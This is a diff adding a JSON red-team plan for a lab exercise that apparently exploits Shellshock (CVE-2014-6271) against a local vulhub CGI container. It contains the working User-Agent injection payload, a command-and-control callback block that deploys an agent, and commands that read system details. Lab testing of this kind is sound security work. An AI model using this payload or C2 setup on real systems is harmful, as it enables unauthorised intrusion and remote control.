@@ -1,0 +1,55 @@
+{
+  "schema": "kara.redteam-plan/v1",
+  "data_nature": "synthetic_lab",
+  "source": "kara-redteam-lab",
+  "plan_id": "lab-vulhub-shellshock-20261223",
+  "targets": [
+    "http://127.0.0.1:18089"
+  ],
+  "c2": {
+    "bind_host": "0.0.0.0",
+    "callback_host": "host.docker.internal",
+    "port": 0,
+    "agent_kind": "go",
+    "agent_path": "/opt/kara-agent"
+  },
+  "initial_access": {
+    "kind": "http-command-injection",
+    "session_id": "www",
+    "session_role": "user",
+    "url": "http://127.0.0.1:18089/victim.cgi",
+    "method": "GET",
+    "location": "header",
+    "header_name": "User-Agent",
+    "inject": "() { :;}; {command}"
+  },
+  "privilege_escalation": {
+    "kind": "none"
+  },
+  "lateral_movement": {
+    "kind": "none"
+  },
+  "persistence": {
+    "kind": "none"
+  },
+  "collection": [
+    {
+      "name": "id",
+      "session": "www",
+      "command": "id"
+    },
+    {
+      "name": "uname",
+      "session": "www",
+      "command": "uname -a"
+    },
+    {
+      "name": "os_release",
+      "session": "www",
+      "command": "cat /etc/os-release"
+    }
+  ],
+  "rollback": true,
+  "reference": "vulhub/vulhub bash/CVE-2014-6271 + base/bash/4.3.0/with-httpd",
+  "plan_sha256": "482b3841f4915efd354568fa480c0674efd33d3f8f2ebb93a27c0587b0a11178"
+}
